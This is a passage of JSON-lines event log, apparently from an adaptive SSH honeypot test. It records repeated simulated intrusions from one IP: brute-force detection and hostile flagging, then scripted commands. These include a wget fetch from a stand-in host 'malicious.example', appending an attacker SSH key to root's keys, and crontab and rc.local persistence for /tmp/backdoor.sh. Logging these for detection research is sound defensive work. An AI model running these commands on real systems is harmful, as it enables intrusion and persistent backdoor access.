+{"ts": "2026-12-18T14:10:10.801508+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "netstat -an"}
+{"ts": "2026-12-18T14:10:12.305950+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "wget http://malicious.example/x.sh"}
+{"ts": "2026-12-18T14:10:13.810049+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir -p /root/.ssh"}
+{"ts": "2026-12-18T14:10:15.314014+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo 'ssh-rsa AAAAFAKEKEY attacker' >> /root/.ssh/authorized"}
+{"ts": "2026-12-18T14:10:16.817140+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "(crontab -l 2>/dev/null; echo '* * * * * /tmp/backdoor.sh') "}
+{"ts": "2026-12-18T14:10:18.321595+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo '/tmp/backdoor.sh' >> /etc/rc.local"}
+{"ts": "2026-12-18T14:10:39.381126+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.success"}
+{"ts": "2026-12-18T14:10:39.381308+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-18T14:10:39.381359+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-18T14:10:41.488155+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "whoami"}
+{"ts": "2026-12-18T14:10:42.993189+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "id"}
+{"ts": "2026-12-18T14:10:44.496913+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "uname -a"}
+{"ts": "2026-12-18T14:10:46.002574+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -la"}
+{"ts": "2026-12-18T14:10:47.507042+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/passwd"}
+{"ts": "2026-12-18T14:10:49.010729+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ps aux"}
+{"ts": "2026-12-18T14:10:50.514861+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "netstat -an"}
+{"ts": "2026-12-18T14:10:52.021079+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "wget http://malicious.example/x.sh"}
+{"ts": "2026-12-18T14:10:53.524639+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir -p /root/.ssh"}
+{"ts": "2026-12-18T14:10:55.029614+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo 'ssh-rsa AAAAFAKEKEY attacker' >> /root/.ssh/authorized"}
+{"ts": "2026-12-18T14:10:56.533035+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "(crontab -l 2>/dev/null; echo '* * * * * /tmp/backdoor.sh') "}
+{"ts": "2026-12-18T14:10:58.037770+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo '/tmp/backdoor.sh' >> /etc/rc.local"}
+{"ts": "2026-12-18T14:11:19.389743+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.failed"}
+{"ts": "2026-12-18T14:11:19.389995+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-18T14:11:19.390315+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-18T14:11:21.195172+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "whoami"}
+{"ts": "2026-12-18T14:11:22.699329+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "id"}
+{"ts": "2026-12-18T14:11:24.204589+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "uname -a"}
+{"ts": "2026-12-18T14:11:25.708520+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -la"}
+{"ts": "2026-12-18T14:11:27.211644+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/passwd"}
+{"ts": "2026-12-18T14:11:28.714536+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ps aux"}
+{"ts": "2026-12-18T14:11:30.518436+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "netstat -an"}
+{"ts": "2026-12-18T14:11:32.022337+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "wget http://malicious.example/x.sh"}
+{"ts": "2026-12-18T14:11:33.224966+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir -p /root/.ssh"}
+{"ts": "2026-12-18T14:11:35.029295+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo 'ssh-rsa AAAAFAKEKEY attacker' >> /root/.ssh/authorized"}
+{"ts": "2026-12-18T14:11:36.231976+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "(crontab -l 2>/dev/null; echo '* * * * * /tmp/backdoor.sh') "}
+{"ts": "2026-12-18T14:11:38.036541+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo '/tmp/backdoor.sh' >> /etc/rc.local"}
+{"ts": "2026-12-18T14:11:58.787449+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.failed"}
+{"ts": "2026-12-18T14:11:58.787711+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-18T14:11:58.787766+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-18T14:12:00.291811+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "whoami"}
+{"ts": "2026-12-18T14:12:01.795045+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "id"}
+{"ts": "2026-12-18T14:12:03.298740+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "uname -a"}
+{"ts": "2026-12-18T14:12:04.802091+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -la"}
+{"ts": "2026-12-18T14:12:06.305269+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/passwd"}
+{"ts": "2026-12-18T14:12:07.809258+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ps aux"}
+{"ts": "2026-12-18T14:12:09.312157+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "netstat -an"}
+{"ts": "2026-12-18T14:12:10.816298+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "wget http://malicious.example/x.sh"}
+{"ts": "2026-12-18T14:12:12.320195+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir -p /root/.ssh"}
+{"ts": "2026-12-18T14:12:13.823057+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo 'ssh-rsa AAAAFAKEKEY attacker' >> /root/.ssh/authorized"}
+{"ts": "2026-12-18T14:12:15.325975+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "(crontab -l 2>/dev/null; echo '* * * * * /tmp/backdoor.sh') "}
+{"ts": "2026-12-18T14:12:16.829465+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo '/tmp/backdoor.sh' >> /etc/rc.local"}
+{"ts": "2026-12-18T14:12:37.579264+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.success"}
+{"ts": "2026-12-18T14:12:37.579445+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-18T14:12:37.579524+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-18T14:12:39.385555+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "whoami"}
+{"ts": "2026-12-18T14:12:40.889494+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "id"}
+{"ts": "2026-12-18T14:12:42.394683+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "uname -a"}
+{"ts": "2026-12-18T14:12:43.900872+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -la"}
+{"ts": "2026-12-18T14:12:45.404897+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/passwd"}
+{"ts": "2026-12-18T14:12:46.909853+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ps aux"}
+{"ts": "2026-12-18T14:12:48.416845+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "netstat -an"}
+{"ts": "2026-12-18T14:12:49.921912+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "wget http://malicious.example/x.sh"}
+{"ts": "2026-12-18T14:12:51.427748+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir -p /root/.ssh"}
+{"ts": "2026-12-18T14:12:52.930841+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo 'ssh-rsa AAAAFAKEKEY attacker' >> /root/.ssh/authorized"}
+{"ts": "2026-12-18T14:12:54.436007+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "(crontab -l 2>/dev/null; echo '* * * * * /tmp/backdoor.sh') "}
+{"ts": "2026-12-18T14:12:55.939814+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo '/tmp/backdoor.sh' >> /etc/rc.local"}
+{"ts": "2026-12-18T14:13:16.709067+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.failed"}
+{"ts": "2026-12-18T14:13:16.709221+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-18T14:13:16.709301+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-18T14:13:18.518331+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "whoami"}
+{"ts": "2026-12-18T14:13:20.023251+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "id"}
+{"ts": "2026-12-18T14:13:21.527608+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "uname -a"}
+{"ts": "2026-12-18T14:13:23.031939+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -la"}
+{"ts": "2026-12-18T14:13:24.535925+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/passwd"}
+{"ts": "2026-12-18T14:13:26.042074+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ps aux"}
+{"ts": "2026-12-18T14:13:27.546539+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "netstat -an"}
+{"ts": "2026-12-18T14:13:29.050720+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "wget http://malicious.example/x.sh"}
+{"ts": "2026-12-18T14:13:30.555991+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir -p /root/.ssh"}
+{"ts": "2026-12-18T14:13:32.061966+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo 'ssh-rsa AAAAFAKEKEY attacker' >> /root/.ssh/authorized"}
+{"ts": "2026-12-18T14:13:33.565945+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "(crontab -l 2>/dev/null; echo '* * * * * /tmp/backdoor.sh') "}
+{"ts": "2026-12-18T14:13:35.069772+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo '/tmp/backdoor.sh' >> /etc/rc.local"}
+{"ts": "2026-12-18T14:13:56.141466+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.success"}
+{"ts": "2026-12-18T14:13:56.141691+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-18T14:13:56.141731+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-18T14:13:57.646350+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "whoami"}
+{"ts": "2026-12-18T14:13:59.449677+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "id"}
+{"ts": "2026-12-18T14:14:00.953268+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "uname -a"}
+{"ts": "2026-12-18T14:14:02.456589+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -la"}
+{"ts": "2026-12-18T14:14:03.960666+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/passwd"}
+{"ts": "2026-12-18T14:14:05.464197+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ps aux"}
+{"ts": "2026-12-18T14:14:06.967419+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "netstat -an"}
+{"ts": "2026-12-18T14:14:08.472283+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "wget http://malicious.example/x.sh"}
+{"ts": "2026-12-18T14:14:09.975159+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir -p /root/.ssh"}
+{"ts": "2026-12-18T14:14:11.478573+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo 'ssh-rsa AAAAFAKEKEY attacker' >> /root/.ssh/authorized"}
+{"ts": "2026-12-18T14:14:12.981840+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "(crontab -l 2>/dev/null; echo '* * * * * /tmp/backdoor.sh') "}
+{"ts": "2026-12-18T14:14:14.485203+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo '/tmp/backdoor.sh' >> /etc/rc.local"}
+{"ts": "2026-12-18T14:14:35.237623+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.failed"}
+{"ts": "2026-12-18T14:14:35.238248+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-18T14:14:35.238366+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-18T14:14:37.043265+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "whoami"}
+{"ts": "2026-12-18T14:14:38.548565+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "id"}
+{"ts": "2026-12-18T14:14:40.052499+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "uname -a"}
+{"ts": "2026-12-18T14:14:41.556381+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -la"}
+{"ts": "2026-12-18T14:14:43.061289+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/passwd"}
+{"ts": "2026-12-18T14:14:44.566172+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ps aux"}
+{"ts": "2026-12-18T14:14:46.070131+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "netstat -an"}
+{"ts": "2026-12-18T14:14:47.574530+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "wget http://malicious.example/x.sh"}
+{"ts": "2026-12-18T14:14:49.079211+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir -p /root/.ssh"}
+{"ts": "2026-12-18T14:14:50.583234+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo 'ssh-rsa AAAAFAKEKEY attacker' >> /root/.ssh/authorized"}
+{"ts": "2026-12-18T14:14:52.087654+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "(crontab -l 2>/dev/null; echo '* * * * * /tmp/backdoor.sh') "}
+{"ts": "2026-12-18T14:14:53.592307+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo '/tmp/backdoor.sh' >> /etc/rc.local"}
+{"ts": "2026-12-18T14:15:14.341724+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.success"}
+{"ts": "2026-12-18T14:15:14.341972+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-18T14:15:14.342065+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-18T14:15:15.846050+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "whoami"}
+{"ts": "2026-12-18T14:15:17.350444+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "id"}
+{"ts": "2026-12-18T14:15:19.153916+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "uname -a"}
+{"ts": "2026-12-18T14:15:20.356650+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -la"}
+{"ts": "2026-12-18T14:15:21.860054+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/passwd"}
+{"ts": "2026-12-18T14:15:23.365274+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ps aux"}
+{"ts": "2026-12-18T14:15:25.169348+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "netstat -an"}
+{"ts": "2026-12-18T14:15:26.373756+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "wget http://malicious.example/x.sh"}
+{"ts": "2026-12-18T14:15:27.878009+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir -p /root/.ssh"}
+{"ts": "2026-12-18T14:15:29.382424+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo 'ssh-rsa AAAAFAKEKEY attacker' >> /root/.ssh/authorized"}
+{"ts": "2026-12-18T14:15:30.886519+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "(crontab -l 2>/dev/null; echo '* * * * * /tmp/backdoor.sh') "}
+{"ts": "2026-12-18T14:15:32.391028+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo '/tmp/backdoor.sh' >> /etc/rc.local"}
+{"ts": "2026-12-18T14:15:53.146829+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.failed"}
+{"ts": "2026-12-18T14:15:53.147083+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-18T14:15:53.147181+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-18T14:15:54.951491+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "whoami"}
+{"ts": "2026-12-18T14:15:56.455727+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "id"}
+{"ts": "2026-12-18T14:15:57.958583+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "uname -a"}
+{"ts": "2026-12-18T14:15:59.461904+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -la"}
+{"ts": "2026-12-18T14:16:00.964831+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/passwd"}
+{"ts": "2026-12-18T14:16:02.470798+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ps aux"}
+{"ts": "2026-12-18T14:16:03.975764+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "netstat -an"}
+{"ts": "2026-12-18T14:16:05.479706+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "wget http://malicious.example/x.sh"}
+{"ts": "2026-12-18T14:16:06.983559+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir -p /root/.ssh"}
+{"ts": "2026-12-18T14:16:08.487694+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo 'ssh-rsa AAAAFAKEKEY attacker' >> /root/.ssh/authorized"}
+{"ts": "2026-12-18T14:16:09.991847+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "(crontab -l 2>/dev/null; echo '* * * * * /tmp/backdoor.sh') "}
+{"ts": "2026-12-18T14:16:11.495824+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo '/tmp/backdoor.sh' >> /etc/rc.local"}
+{"ts": "2026-12-18T14:16:32.241510+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.failed"}
+{"ts": "2026-12-18T14:16:32.241767+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-18T14:16:32.241870+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-18T14:16:34.047690+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "whoami"}
+{"ts": "2026-12-18T14:16:35.551433+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "id"}
+{"ts": "2026-12-18T14:16:37.054328+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "uname -a"}
+{"ts": "2026-12-18T14:16:38.558954+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -la"}
+{"ts": "2026-12-18T14:16:40.061448+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/passwd"}
+{"ts": "2026-12-18T14:16:41.564497+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ps aux"}
+{"ts": "2026-12-18T14:16:43.068353+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "netstat -an"}
+{"ts": "2026-12-18T14:16:44.572560+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "wget http://malicious.example/x.sh"}
+{"ts": "2026-12-18T14:16:46.077359+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir -p /root/.ssh"}
+{"ts": "2026-12-18T14:16:47.581028+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo 'ssh-rsa AAAAFAKEKEY attacker' >> /root/.ssh/authorized"}
+{"ts": "2026-12-18T14:16:49.084700+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "(crontab -l 2>/dev/null; echo '* * * * * /tmp/backdoor.sh') "}
+{"ts": "2026-12-18T14:16:50.589429+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo '/tmp/backdoor.sh' >> /etc/rc.local"}
+{"ts": "2026-12-18T14:17:11.342392+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.failed"}
+{"ts": "2026-12-18T14:17:11.342685+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-18T14:17:11.342745+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-18T14:17:13.148003+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "whoami"}
+{"ts": "2026-12-18T14:17:14.651760+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "id"}
+{"ts": "2026-12-18T14:17:16.155030+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "uname -a"}
+{"ts": "2026-12-18T14:17:17.659013+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -la"}
+{"ts": "2026-12-18T14:17:19.162522+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/passwd"}
+{"ts": "2026-12-18T14:17:20.667087+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ps aux"}
+{"ts": "2026-12-18T14:17:22.171745+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "netstat -an"}
+{"ts": "2026-12-18T14:17:23.675655+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "wget http://malicious.example/x.sh"}
+{"ts": "2026-12-18T14:17:25.179216+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir -p /root/.ssh"}
+{"ts": "2026-12-18T14:17:26.682829+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo 'ssh-rsa AAAAFAKEKEY attacker' >> /root/.ssh/authorized"}
+{"ts": "2026-12-18T14:17:28.186574+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "(crontab -l 2>/dev/null; echo '* * * * * /tmp/backdoor.sh') "}
+{"ts": "2026-12-18T14:17:29.690478+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo '/tmp/backdoor.sh' >> /etc/rc.local"}
+{"ts": "2026-12-18T14:17:50.136834+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.success"}
+{"ts": "2026-12-18T14:17:50.137022+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
+{"ts": "2026-12-18T14:17:50.137079+00:00", "event": "DETECTION", "ip": "172.20.10.3", "detail": "ip_flagged_hostile"}
+{"ts": "2026-12-18T14:17:51.943084+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "whoami"}
+{"ts": "2026-12-18T14:17:53.446622+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "id"}
+{"ts": "2026-12-18T14:17:54.951006+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "uname -a"}
+{"ts": "2026-12-18T14:17:56.456143+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ls -la"}
+{"ts": "2026-12-18T14:17:57.959365+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "cat /etc/passwd"}
+{"ts": "2026-12-18T14:17:59.462787+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "ps aux"}
+{"ts": "2026-12-18T14:18:00.966948+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "netstat -an"}
+{"ts": "2026-12-18T14:18:02.471155+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "wget http://malicious.example/x.sh"}
+{"ts": "2026-12-18T14:18:03.974997+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "mkdir -p /root/.ssh"}
+{"ts": "2026-12-18T14:18:05.477741+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo 'ssh-rsa AAAAFAKEKEY attacker' >> /root/.ssh/authorized"}
+{"ts": "2026-12-18T14:18:06.981168+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "(crontab -l 2>/dev/null; echo '* * * * * /tmp/backdoor.sh') "}
+{"ts": "2026-12-18T14:18:08.484629+00:00", "event": "POST_ADAPT_COMMAND", "ip": "172.20.10.3", "detail": "echo '/tmp/backdoor.sh' >> /etc/rc.local"}
+{"ts": "2026-12-18T14:18:29.235553+00:00", "event": "FIRST_MALICIOUS", "ip": "172.20.10.3", "detail": "cowrie.login.success"}
+{"ts": "2026-12-18T14:18:29.235766+00:00", "event": "ADAPTATION_TRIGGERED", "ip": "172.20.10.3", "detail": "bruteforce_detected_after_3_login_attempts"}
